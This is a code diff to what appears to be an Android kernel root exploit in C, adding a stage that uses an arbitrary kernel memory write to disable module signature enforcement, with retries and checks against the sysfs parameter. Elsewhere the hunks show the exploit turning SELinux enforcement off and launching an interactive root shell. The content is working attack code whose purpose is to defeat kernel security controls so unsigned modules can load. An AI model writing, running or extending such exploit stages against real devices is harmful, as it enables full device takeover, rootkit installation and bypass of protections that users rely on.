@@ -54,6 +54,7 @@ const struct kernel_offsets *active_offsets = NULL;
 #define EMPTY_ZERO_PAGE_OFF           active_offsets->off_empty_zero_page
 #define ROOT_TASK_GROUP_OFF           active_offsets->off_root_task_group
 #define KPTR_RESTRICT_OFF             active_offsets->off_kptr_restrict
+#define SIG_ENFORCE_OFF               active_offsets->off_sig_enforce
 #define SELINUX_BLOB_SIZES_OFF        active_offsets->off_selinux_blob_sizes
 #define SECURITY_HOOK_HEADS_OFF       active_offsets->off_security_hook_heads
 #define KMALLOC_CACHES_OFF            active_offsets->off_kmalloc_caches
@@ -866,6 +867,31 @@ static int check_selinux_off(void) {
   return b[0] == '0';
 }
 
+/* 0 = enforced, 1 = off/absent, -1 = unreadable */
+static int check_sig_enforce_off(void) {
+  int fd = open("/sys/module/module/parameters/sig_enforce", O_RDONLY);
+  if (fd < 0) return errno == ENOENT ? 1 : -1;
+  char b[8] = {0};
+  read(fd, b, sizeof(b) - 1);
+  close(fd);
+  return b[0] == 'N' || b[0] == '0';
+}
+
+static void disable_sig_enforce(void) {
+  if (!active_offsets || !active_offsets->off_sig_enforce) return;
+  int st = check_sig_enforce_off();
+  if (st == 1) { pr_success("sig_enforce already off\n"); return; }
+  for (int att = 1; att <= 5; att++) {
+    slab_drain();
+    pr_info("W1b attempt %d/5: sig_enforce\n", att);
+    do_one_write(KIMAGE_TEXT_BASE + SIG_ENFORCE_OFF, "W1b: sig_enforce", 1);
+    usleep(100000);
+    st = check_sig_enforce_off();
+    if (st == 1) { pr_success("sig_enforce DISABLED (unsigned modules allowed)\n"); return; }
+  }
+  pr_warning("W1b: sig_enforce not verified off\n");
+}
+
 static void fix_selinux_policy(void) {
   static const char fix_script[] =
     "#!/system/bin/sh\n"
@@ -929,6 +955,7 @@ static void write_root_script(void) {
     "echo 0 > /sys/fs/selinux/enforce; echo '[*] syswrite='$?\n"
     "setprop debug.ghostlock 1 2>/dev/null; echo '[*] setprop='$?\n"
     "echo '[*] enforce='$(cat /sys/fs/selinux/enforce 2>/dev/null)\n"
+    "echo '[*] sig_enforce='$(cat /sys/module/module/parameters/sig_enforce 2>/dev/null)\n"
     "if [ -t 0 ]; then exec /system/bin/sh -i; fi\n";
   write(sfd, script, strlen(script));
   close(sfd);
@@ -1190,6 +1217,8 @@ int run_exploit(int argc, char **argv) {
   } else {
     pr_success("SELinux off (UMH or already)\n");
   }
+
+  disable_sig_enforce();
 
   /* Phase 2: Check if UMH root succeeded */
   if (root_child_done) {
